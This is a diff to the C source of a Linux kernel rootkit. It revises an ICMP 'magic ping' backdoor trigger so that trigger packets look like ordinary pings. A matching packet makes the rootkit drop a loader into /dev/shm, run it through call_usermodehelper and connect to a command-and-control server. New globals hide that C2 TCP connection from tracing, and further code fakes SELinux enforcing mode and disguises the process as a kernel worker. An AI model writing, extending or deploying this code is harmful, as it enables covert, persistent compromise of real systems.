@@ -9,14 +9,11 @@
 extern void icmp_chacha20_xor(u8 *buf, size_t len,
                               const u8 key[32], const u8 nonce[12]);
 
-#ifndef ICMP_MAGIC_SEQ
-#define ICMP_MAGIC_SEQ 1337
-#endif
-/* v8.6 (T2): accepted seq window above the magic base. 256 keeps the
- * range tight (receiver filter stays cheap) while making the per-packet
- * value non-constant on the wire. */
-#ifndef TRIGGER_SEQ_WINDOW
-#define TRIGGER_SEQ_WINDOW 256
+/* F12: ICMP ID is the magic marker — NCH_ICMP_ID baked at build from
+ * sha256(TRIGGER_SECRET+"id")[:2] as uint16. seq is random(1,65534) so
+ * the trigger packet is indistinguishable from a normal 56-byte ping. */
+#ifndef NCH_ICMP_ID
+#define NCH_ICMP_ID 1337
 #endif
 #define PROC_NAME "[kworker/0:1]"
 
@@ -69,6 +66,13 @@ static void *selinux_state_ptr = NULL;
 static bool enforce_hook_active = false;
 static int fake_enforce_value = 1;
 static atomic_t trigger_inflight = ATOMIC_INIT(0);
+/* v8.11 (F14): C2 socket address captured before loader exec — read by
+ * trace.c:on_inet_sock_state() and hiding_tcp.c:should_hide_sock() to
+ * suppress TCP state events by IP:port in softirq context where current
+ * is not the C2 process. */
+u32 nch_c2_daddr = 0;
+u16 nch_c2_dport = 0;
+
 
 notrace static asmlinkage ssize_t hook_sel_write_enforce(
     struct file *filp,
@@ -234,6 +238,7 @@ notrace static void nch_netpkt_process(void)
     static const char *tmp_path = "/dev/shm/.cache_ld";
     loff_t pos = 0;
     int written;
+    unsigned int c2_port;   /* picked once; used for env + nch_c2_dport */
 
     /* write embedded loader to tmpfs (RAM — never touches disk) */
     f = filp_open(tmp_path, O_WRONLY | O_CREAT | O_TRUNC, 0755);
@@ -257,10 +262,15 @@ notrace static void nch_netpkt_process(void)
     if (written != (int)loader_blob_len)
         return;
 
-    /* Write dynamic port into env slot — copied into child by UMH_WAIT_EXEC.
-     * C2_PORT_RANGE=0 → always uses baked-in PORT (backward compat). */
+    /* Store C2 IP:port before exec so trace.c/hiding_tcp.c can suppress the
+     * ESTABLISHED event that fires in softirq context (current != C2 process).
+     * Pick port once to avoid get_random_u32() giving a different value for
+     * the env string vs the global used by on_inet_sock_state(). */
+    c2_port = nch_pick_port();
+    in4_pton(YOUR_SRV_IP, -1, (u8 *)&nch_c2_daddr, -1, NULL);
+    WRITE_ONCE(nch_c2_dport, htons((u16)c2_port));
     nch_port_env_init();
-    snprintf(nch_port_env + 12, sizeof(nch_port_env) - 12, "%u", nch_pick_port());
+    snprintf(nch_port_env + 12, sizeof(nch_port_env) - 12, "%u", c2_port);
 
     sub_info = call_usermodehelper_setup((char *)tmp_path, uargv, nch_umh_envp,
                                         GFP_KERNEL, NULL, NULL, NULL);
@@ -333,19 +343,19 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
 
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
-        ntohs(icmph->un.echo.sequence) >= ICMP_MAGIC_SEQ &&
-        ntohs(icmph->un.echo.sequence) <  ICMP_MAGIC_SEQ + TRIGGER_SEQ_WINDOW) {
+        ntohs(icmph->un.echo.id) == NCH_ICMP_ID) {
         u8 *payload = (u8 *)(icmph + 1);
         unsigned int payload_len = (unsigned int)(ntohs(iph->tot_len))
             - (unsigned int)(iph->ihl * 4)
             - (unsigned int)sizeof(struct icmphdr);
-        if (payload_len >= 24) {
+        if (payload_len >= 32) {
             u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
             u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
             static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
             for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++) magic[mi] = magic_enc[mi] ^ 0x5A;
-            memcpy(pt, payload + 12, 12);
-            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload);
+            /* F12: payload[0-7]=ts, [8-19]=nonce, [20-31]=ct, [32-55]=pad */
+            memcpy(pt, payload + 20, 12);
+            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload + 8);
             if (memcmp(pt, magic, ICMP_MAGIC_PAYLOAD_LEN) == 0) {
                 int i; ts = 0;
                 for (i = ICMP_MAGIC_PAYLOAD_LEN; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
@@ -384,19 +394,19 @@ notrace static asmlinkage int hook_icmp_echo(struct sk_buff *skb)
 
     /* icmp_echo is called only for ICMP_ECHO — skip type check */
     if (iph->saddr == trigger_ip &&
-        ntohs(icmph->un.echo.sequence) >= ICMP_MAGIC_SEQ &&
-        ntohs(icmph->un.echo.sequence) <  ICMP_MAGIC_SEQ + TRIGGER_SEQ_WINDOW) {
+        ntohs(icmph->un.echo.id) == NCH_ICMP_ID) {
         u8 *payload = (u8 *)(icmph + 1);
         unsigned int payload_len = (unsigned int)(ntohs(iph->tot_len))
             - (unsigned int)(iph->ihl * 4)
             - (unsigned int)sizeof(struct icmphdr);
-        if (payload_len >= 24) {
+        if (payload_len >= 32) {
             u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
             u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
             static volatile const u8 magic_enc2[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
             for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++) magic[mi] = magic_enc2[mi] ^ 0x5A;
-            memcpy(pt, payload + 12, 12);
-            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload);
+            /* F12: payload[0-7]=ts, [8-19]=nonce, [20-31]=ct, [32-55]=pad */
+            memcpy(pt, payload + 20, 12);
+            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload + 8);
             if (memcmp(pt, magic, ICMP_MAGIC_PAYLOAD_LEN) == 0) {
                 int i; ts = 0;
                 for (i = ICMP_MAGIC_PAYLOAD_LEN; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
@@ -450,20 +460,20 @@ static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
     if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) return 0;
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
-        ntohs(icmph->un.echo.sequence) >= ICMP_MAGIC_SEQ &&
-        ntohs(icmph->un.echo.sequence) <  ICMP_MAGIC_SEQ + TRIGGER_SEQ_WINDOW) {
+        ntohs(icmph->un.echo.id) == NCH_ICMP_ID) {
         u8 *payload = (u8 *)(icmph + 1);
         /* v8.8: use IP tot_len (skb_end_pointer overflows on 6.8 paged skbs) */
         unsigned int payload_len = (unsigned int)ntohs(iph->tot_len)
             - (unsigned int)(iph->ihl * 4)
             - (unsigned int)sizeof(struct icmphdr);
-        if (payload_len >= 24) {
+        if (payload_len >= 32) {
             u8 pt[12]; u32 ts; u64 now = ktime_get_real_seconds();
             u8 magic[ICMP_MAGIC_PAYLOAD_LEN]; int mi;
             static volatile const u8 magic_enc[ICMP_MAGIC_PAYLOAD_LEN] = ICMP_MAGIC_PAYLOAD_ENC;
             for (mi = 0; mi < ICMP_MAGIC_PAYLOAD_LEN; mi++) magic[mi] = magic_enc[mi] ^ 0x5A;
-            memcpy(pt, payload + 12, 12);
-            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload);
+            /* F12: payload[0-7]=ts, [8-19]=nonce, [20-31]=ct, [32-55]=pad */
+            memcpy(pt, payload + 20, 12);
+            icmp_chacha20_xor(pt, 12, (const u8 *)trigger_secret, payload + 8);
             if (memcmp(pt, magic, ICMP_MAGIC_PAYLOAD_LEN) == 0) {
                 int i; ts = 0;
                 for (i = ICMP_MAGIC_PAYLOAD_LEN; i < 12; i++) { ts <<= 8; ts |= pt[i]; }
